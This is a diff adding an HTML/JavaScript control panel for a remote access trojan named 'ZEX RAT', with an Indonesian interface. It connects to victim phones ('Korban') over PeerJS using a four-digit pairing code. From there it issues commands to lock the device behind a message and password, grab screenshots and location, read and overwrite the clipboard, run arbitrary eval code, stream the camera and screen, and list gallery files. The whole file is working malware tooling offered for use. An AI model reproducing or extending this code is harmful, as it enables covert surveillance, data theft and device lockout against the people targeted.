@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>ZEX RAT - Attacker</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', monospace; }
+        body { background: #0a0a0a; color: #ff3333; padding: 16px; }
+        .container { max-width: 1200px; margin: auto; }
+        .tab-bar { display: flex; gap: 12px; margin-bottom: 20px; border-bottom: 2px solid #ff3333; flex-wrap: wrap; }
+        .tab-btn { background: none; border: none; color: #ff3333; font-size: 18px; font-weight: bold; padding: 8px 20px; border-radius: 30px; cursor: pointer; }
+        .tab-btn.active { background: #ff3333; color: #000; }
+        .page { display: none; }
+        .page.active { display: block; }
+        .card { background: #111; border: 1px solid #ff3333; border-radius: 20px; padding: 20px; margin-bottom: 20px; }
+        .flex { display: flex; flex-wrap: wrap; gap: 10px; align-items: center; }
+        button, input { background: #1a1a1a; color: #ff3333; border: 1px solid #ff3333; padding: 10px 14px; border-radius: 12px; cursor: pointer; }
+        button:hover { background: #ff3333; color: #000; }
+        .device-card { background: #1a1a1a; border: 1px solid #ff3333; border-radius: 16px; padding: 15px; margin-bottom: 12px; cursor: pointer; }
+        .log { background: #0a0a0a; border: 1px solid #ff3333; height: 200px; overflow-y: auto; padding: 10px; font-size: 12px; border-radius: 12px; }
+        .home-widget { display: flex; gap: 30px; background: #111; border: 2px solid #ff3333; border-radius: 32px; padding: 20px; align-items: center; flex-wrap: wrap; }
+        .widget-left { flex: 1; font-size: 48px; text-align: center; background: #1a1a1a; padding: 40px; border-radius: 24px; }
+        .widget-right { flex: 2; min-width: 300px; background: #0a0a0a; border-radius: 24px; aspect-ratio: 16/9; border: 1px solid #ff3333; display: flex; align-items: center; justify-content: center; }
+        video { width: 100%; height: 100%; object-fit: cover; }
+    </style>
+    <script src="https://unpkg.com/peerjs@1.5.4/dist/peerjs.min.js"></script>
+</head>
+<body>
+<div class="container">
+    <div class="tab-bar">
+        <button class="tab-btn active" data-tab="home">🏠 HOME</button>
+        <button class="tab-btn" data-tab="tools">🛠️ TOOLS</button>
+        <button class="tab-btn" data-tab="rat">🎮 RAT CONTROL</button>
+        <button class="tab-btn" data-tab="monitor">📡 MONITORING</button>
+    </div>
+    <div id="homePage" class="page active">
+        <div class="home-widget">
+            <div class="widget-left">DENIZ</div>
+            <div class="widget-right" id="videoWidget"><div style="color:#ff3333">▶️ Klik upload video</div><video id="userVideo" style="display:none" controls loop></video></div>
+        </div>
+        <div class="card"><p>Attacker ID: <span id="homePeerId">-</span> | Status: <span id="homeConnStatus">Belum ada perangkat</span></p></div>
+    </div>
+    <div id="toolsPage" class="page">
+        <div class="card"><h2>➕ ADD PERANGKAT</h2><div class="flex"><input type="text" id="pairCode" maxlength="4" placeholder="4 digit code" style="width:120px"><button id="addDeviceBtn">Tambah</button></div><div id="deviceList" style="margin-top:20px"><p>Belum ada perangkat.</p></div></div>
+    </div>
+    <div id="ratPage" class="page">
+        <div class="card"><h2>🎮 RAT CONTROL - <span id="ratDeviceName">Pilih perangkat</span></h2><div class="flex"><span>🔋 Baterai: <span id="ratBattery">-</span></span><span>📱 RAM: <span id="ratRam">-</span></span></div></div>
+        <div class="card"><h3>⚡ PERINTAH</h3><div style="display:grid; grid-template-columns:repeat(auto-fill,minmax(140px,1fr)); gap:10px">
+            <button id="lockBtn">🔒 LOCK</button><button id="unlockBtn">🔓 UNLOCK</button>
+            <button id="senterOnBtn">🔦 SENTER ON</button><button id="senterOffBtn">💡 OFF</button>
+            <button id="screenshotBtn">📸 SCREENSHOT</button><button id="locationBtn">📍 LOKASI</button>
+            <button id="vibrateBtn">📳 VIBRATE</button><button id="notifBtn">🔔 NOTIF</button>
+            <button id="getClipBtn">📋 GET CLIP</button><button id="setClipBtn">✏️ SET CLIP</button>
+            <button id="evalBtn">💀 EVAL</button><button id="uaBtn">🖥️ USER AGENT</button>
+            <button id="setBatteryBtn">🔋 SET BATTERY</button><button id="changeWpBtn">🖼️ WALLPAPER</button>
+        </div><div class="flex"><input type="text" id="customCmd" placeholder="eval:..." style="flex:2"><button id="customSendBtn">▶️</button></div></div>
+        <div class="card"><h3>📡 LOG</h3><div class="log" id="ratLog"></div></div>
+    </div>
+    <div id="monitorPage" class="page">
+        <div class="card"><h2>📡 MONITORING - <span id="monDeviceName">Pilih perangkat</span></h2></div>
+        <div class="card"><h3>📷 CAMERA</h3><video id="cameraVideo" autoplay playsinline muted style="width:100%"></video><div class="flex"><button id="startCamBtn">START</button><button id="stopCamBtn">STOP</button></div></div>
+        <div class="card"><h3>🖥️ SCREEN</h3><video id="screenVideo" autoplay playsinline muted style="width:100%"></video><div class="flex"><button id="startScreenBtn">START</button><button id="stopScreenBtn">STOP</button></div></div>
+        <div class="card"><h3>📁 GALERI</h3><button id="galleryBtn">LIHAT GALERI</button><div class="log" id="galleryLog" style="height:150px"></div></div>
+    </div>
+</div>
+<script>
+    let devices = [], currentDeviceIndex = null;
+    let peer = new Peer();
+    peer.on('open', id => { document.getElementById('homePeerId').innerText = id; addLog(`✅ Attacker ID: ${id}`); });
+    document.getElementById('addDeviceBtn').onclick = () => {
+        let code = document.getElementById('pairCode').value.trim();
+        if (!code || code.length !== 4) return alert("Masukkan 4 digit kode!");
+        if (devices.find(d => d.peerId === code)) return alert("Sudah ada");
+        let conn = peer.connect(code);
+        conn.on('open', () => {
+            let dev = { id: Date.now(), peerId: code, name: `Korban_${code}`, battery: '?', ram: '?', conn, cameraCall: null, screenCall: null };
+            devices.push(dev);
+            setupDeviceChannel(dev);
+            updateDeviceList();
+            addLog(`✅ ${code} terhubung`);
+        });
+        conn.on('error', e => alert(`Gagal: ${e}`));
+        document.getElementById('pairCode').value = '';
+    };
+    function setupDeviceChannel(dev) {
+        dev.conn.on('data', data => {
+            try {
+                let msg = JSON.parse(data);
+                if (msg.type === 'result') {
+                    addLog(`[${dev.name}] ${msg.data}`);
+                    if (msg.data.includes('Battery:')) dev.battery = msg.data.split('Battery:')[1].trim();
+                    if (msg.data.includes('RAM:')) dev.ram = msg.data.split('RAM:')[1].trim();
+                    updateDeviceList();
+                    if (currentDeviceIndex !== null && devices[currentDeviceIndex]?.id === dev.id) {
+                        document.getElementById('ratBattery').innerText = dev.battery;
+                        document.getElementById('ratRam').innerText = dev.ram;
+                    }
+                } else if (msg.type === 'screenshot') addLog(`[${dev.name}] Screenshot diterima`);
+                else if (msg.type === 'gallery_item') document.getElementById('galleryLog').innerHTML += `📁 ${msg.data.name}\n`;
+                else if (msg.type === 'gallery_end') addLog(`[${dev.name}] ${msg.data}`);
+            } catch(e) {}
+        });
+        dev.conn.on('close', () => { devices = devices.filter(d => d.id !== dev.id); updateDeviceList(); if (currentDeviceIndex !== null && devices[currentDeviceIndex]?.id === dev.id) currentDeviceIndex = null; });
+    }
+    function updateDeviceList() {
+        let container = document.getElementById('deviceList');
+        if (!devices.length) { container.innerHTML = '<p>Belum ada perangkat.</p>'; return; }
+        container.innerHTML = '';
+        devices.forEach((dev, idx) => {
+            let div = document.createElement('div'); div.className = 'device-card';
+            div.innerHTML = `<div class="device-name">📱 ${dev.name}</div><div>🔋 ${dev.battery} | RAM ${dev.ram}</div>`;
+            div.onclick = () => {
+                currentDeviceIndex = idx;
+                let sel = devices[currentDeviceIndex];
+                document.getElementById('ratDeviceName').innerText = sel.name;
+                document.getElementById('monDeviceName').innerText = sel.name;
+                document.getElementById('ratBattery').innerText = sel.battery;
+                document.getElementById('ratRam').innerText = sel.ram;
+                addLog(`🔗 Beralih ke ${sel.name}`);
+            };
+            container.appendChild(div);
+        });
+    }
+    function getCurrentDevice() {
+        if (currentDeviceIndex === null || !devices[currentDeviceIndex]) { alert("Pilih perangkat di TOOLS!"); return null; }
+        return devices[currentDeviceIndex];
+    }
+    function sendCommand(cmd, payload = {}) {
+        let dev = getCurrentDevice(); if (!dev) return;
+        dev.conn.send(JSON.stringify({ command: cmd, ...payload }));
+        addLog(`📤 ${cmd}`);
+    }
+    function sendLock() {
+        let dev = getCurrentDevice(); if (!dev) return;
+        let msg = prompt("Pesan lock:", "🔒 Dikunci oleh ZEX RAT");
+        if (!msg) return;
+        let pwd = prompt("Password unlock:");
+        if (!pwd) return;
+        let blinkSpeed = prompt("Kecepatan kedip senter (ms, contoh: 300 = cepat, 1000 = lambat):", "300");
+        let speed = parseInt(blinkSpeed);
+        if (isNaN(speed)) speed = 300;
+        sendCommand('lock', { message: msg, password: pwd, blinkSpeed: speed });
+        addLog(`🔒 Lock dikirim (blink ${speed}ms)`);
+    }
+    document.getElementById('lockBtn').onclick = sendLock;
+    document.getElementById('unlockBtn').onclick = () => sendCommand('unlock');
+    document.getElementById('senterOnBtn').onclick = () => sendCommand('flashlight', { state: true });
+    document.getElementById('senterOffBtn').onclick = () => sendCommand('flashlight', { state: false });
+    document.getElementById('screenshotBtn').onclick = () => sendCommand('screenshot');
+    document.getElementById('locationBtn').onclick = () => sendCommand('getLocation');
+    document.getElementById('vibrateBtn').onclick = () => sendCommand('vibrate');
+    document.getElementById('notifBtn').onclick = () => { let t=prompt("Judul"); let b=prompt("Isi"); if(t) sendCommand('notification',{title:t,body:b}); };
+    document.getElementById('getClipBtn').onclick = () => sendCommand('getClipboard');
+    document.getElementById('setClipBtn').onclick = () => { let t=prompt("Teks"); if(t) sendCommand('setClipboard',{text:t}); };
+    document.getElementById('evalBtn').onclick = () => sendCommand('execute', { code: 'eval:alert("Hacked")' });
+    document.getElementById('uaBtn').onclick = () => sendCommand('execute', { code: 'getUserAgent' });
+    document.getElementById('setBatteryBtn').onclick = () => { let p=prompt("Baterai %"); if(p) sendCommand('set_battery',{level:parseInt(p)}); };
+    document.getElementById('changeWpBtn').onclick = () => {
+        let inp = document.createElement('input'); inp.type='file'; inp.accept='image/*';
+        inp.onchange = (e) => { let f=e.target.files[0]; if(f){ let r=new FileReader(); r.onload=(ev)=>{ sendCommand('change_wallpaper',{imageBase64:ev.target.result.split(',')[1],filename:f.name}); }; r.readAsDataURL(f); } };
+        inp.click();
+    };
+    document.getElementById('customSendBtn').onclick = () => { let cmd=document.getElementById('customCmd').value; if(cmd) sendCommand('execute',{code:cmd}); document.getElementById('customCmd').value=''; };
+    document.getElementById('startCamBtn').onclick = () => sendCommand('camera_start');
+    document.getElementById('stopCamBtn').onclick = () => sendCommand('camera_stop');
+    document.getElementById('startScreenBtn').onclick = () => sendCommand('screen_start');
+    document.getElementById('stopScreenBtn').onclick = () => sendCommand('screen_stop');
+    document.getElementById('galleryBtn').onclick = () => { sendCommand('monitor_gallery'); document.getElementById('galleryLog').innerHTML=''; };
+    peer.on('call', (call) => {
+        let dev = devices.find(d => d.peerId === call.peer);
+        if (!dev) return;
+        if (call.metadata?.type === 'camera') { call.answer(); call.on('stream', s => { if (currentDeviceIndex!==null && devices[currentDeviceIndex]?.id===dev.id) document.getElementById('cameraVideo').srcObject=s; }); dev.cameraCall=call; }
+        else if (call.metadata?.type === 'screen') { call.answer(); call.on('stream', s => { if (currentDeviceIndex!==null && devices[currentDeviceIndex]?.id===dev.id) document.getElementById('screenVideo').srcObject=s; }); dev.screenCall=call; }
+        else call.answer();
+    });
+    document.querySelectorAll('.tab-btn').forEach(btn => {
+        btn.onclick = () => {
+            let tab = btn.getAttribute('data-tab');
+            document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+            document.getElementById(tab+'Page').classList.add('active');
+            document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+            btn.classList.add('active');
+        };
+    });
+    document.getElementById('videoWidget').onclick = () => {
+        let inp = document.createElement('input'); inp.type='file'; inp.accept='video/*';
+        inp.onchange = (e) => { let f=e.target.files[0]; if(f){ let url=URL.createObjectURL(f); let vid=document.getElementById('userVideo'); vid.src=url; vid.style.display='block'; vid.play(); } };
+        inp.click();
+    };
+    function addLog(msg) { let l=document.getElementById('ratLog'); l.innerHTML+=`[${new Date().toLocaleTimeString()}] ${msg}\n`; l.scrollTop=l.scrollHeight; }
+</script>
+</body>
+</html>
